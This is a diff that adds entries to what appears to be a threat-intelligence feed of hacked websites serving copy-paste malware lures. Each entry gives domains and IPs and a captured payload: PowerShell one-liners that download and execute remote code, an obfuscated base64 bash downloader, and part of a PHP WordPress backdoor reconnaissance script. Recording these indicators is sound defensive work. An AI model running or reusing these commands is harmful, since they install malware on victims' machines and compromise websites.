@@ -831,5 +831,167 @@
     ],
     "ReportId": "cmxo990qj16d90omll6fm3m4o",
     "ScannedAt": "2026-12-15T05:22:32.330000+00:00"
+  },
+  {
+    "UrlDomain": "sunnytrans.com.vn",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "172.237.90.73"
+    ],
+    "Related": [],
+    "Payload": "_e363=e275b1641e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzUxZWRjNjYyMmMwMmIxYTI0YTYwMTNmNmEzYWUzYzYyMTgxOWNjZjZmMjZlMzA3ZjZlZGE4YWRhNjFjZWYzN2UnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxock8yt16so0omll1vawrbe",
+    "ScannedAt": "2026-12-15T06:55:15.368000+00:00"
+  },
+  {
+    "UrlDomain": "corksecuritygates.com",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
+    ],
+    "IP": [
+      "192.254.234.237"
+    ],
+    "Related": [],
+    "Payload": "$tok='K83TeoPKJ8CF1XH3_07QbnTRW3cC6VAzsWqBYb6FAas';$id='cfd1ba9cccd490c3';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxociwpf16s80oml5kc7wvxd",
+    "ScannedAt": "2026-12-15T06:54:12.837000+00:00"
+  },
+  {
+    "UrlDomain": "atharv.kalkus.de",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/88eb7efdbdc4f4c5"
+    ],
+    "IP": [
+      "91.98.185.113"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29955293",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/88eb7efdbdc4f4c5'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/88eb7efdbdc4f4c5"
+    ],
+    "ReportId": "cmxoci6ta16rn0oml765yvsr1",
+    "ScannedAt": "2026-12-15T06:53:39.284000+00:00"
+  },
+  {
+    "UrlDomain": "myfinb.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer",
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "74.91.222.74"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxoci1gm16qc0omlreuhy30r",
+    "ScannedAt": "2026-12-15T06:53:32.283000+00:00"
+  },
+  {
+    "UrlDomain": "dinemacau.co.nz",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "114.23.49.124"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxochju016oq0omljw06p0bl",
+    "ScannedAt": "2026-12-15T06:53:09.484000+00:00"
+  },
+  {
+    "UrlDomain": "mail.alshahinfuel.online",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/b4b58a2310db72a9"
+    ],
+    "IP": [
+      "162.241.216.86"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29955292",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29955292",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&_v=29955292",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29955292",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/b4b58a2310db72a9'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/b4b58a2310db72a9"
+    ],
+    "ReportId": "cmxochj6l16ol0omllqbun072",
+    "ScannedAt": "2026-12-15T06:53:08.609000+00:00"
+  },
+  {
+    "UrlDomain": "ritterhuder-montage-service.de",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "89.110.151.104"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxocgrxs16nr0omly44d2iu2",
+    "ScannedAt": "2026-12-15T06:52:33.342000+00:00"
   }
 ]
